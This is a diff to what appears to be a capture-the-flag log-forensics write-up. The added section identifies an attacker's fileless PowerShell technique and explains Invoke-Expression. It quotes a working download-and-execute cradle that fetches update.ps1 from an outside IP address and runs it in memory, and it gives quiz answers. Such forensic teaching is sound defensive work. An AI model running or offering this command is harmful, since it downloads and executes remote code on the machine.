@@ -64,3 +64,9 @@ Your job is to walk backward through the logs, stage by stage, and reconstruct e
 </p>
 
 - Answer: `http://179.197.236.7/update.ps1`
+
+### Which PowerShell command did the attacker use to run the downloaded script directly in memory?
+
+- Above, we can see the fully decoded command is `iEX (New-Object Net.WebClient).DownloadString('http://179.197.236.7/update.ps1')`. The first part, `iEX` short for `Invoke-Expression`, which tells PowerShell to execute the downloaded script directly in memory. This allows the script to run without needing to be saved as a file on the system
+
+- Answer: `IEX`
